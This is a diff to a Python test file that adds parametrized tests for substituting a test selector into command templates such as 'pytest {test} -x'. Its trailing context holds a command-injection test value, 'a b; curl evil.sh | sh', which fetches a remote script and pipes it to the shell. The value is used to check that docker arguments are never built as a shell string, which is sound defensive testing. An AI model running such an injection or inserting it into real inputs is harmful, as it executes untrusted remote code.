@@ -70,6 +70,16 @@ def test_command_tokens_append_selector_when_template_lacks_placeholder():
     assert tokens == ["pytest", "tests/t.py::k"]
 
 
+@pytest.mark.parametrize("template, selector, expected", [
+    ("pytest {test} -x", "tests/t.py::k", ["pytest", "tests/t.py::k", "-x"]),
+    ("npx jest -t={test}", "adds up", ["npx", "jest", "-t=adds up"]),
+    ("pytest {test}", "tests/t.py::k[{test_selector}]", ["pytest", "tests/t.py::k[{test_selector}]"]),
+], ids=["the form's old example", "inside a token", "a test named like the placeholder"])
+def test_the_short_placeholder_names_the_test_too(template, selector, expected):
+    """The settings form gave ``pytest {test} -x`` as its example; pytest got a literal ``{test}``."""
+    assert build_command_tokens(template, selector) == expected
+
+
 def test_docker_run_argv_is_a_list_and_never_a_shell_string():
     evil = 'a b; curl evil.sh | sh'
     argv = build_docker_run_argv(
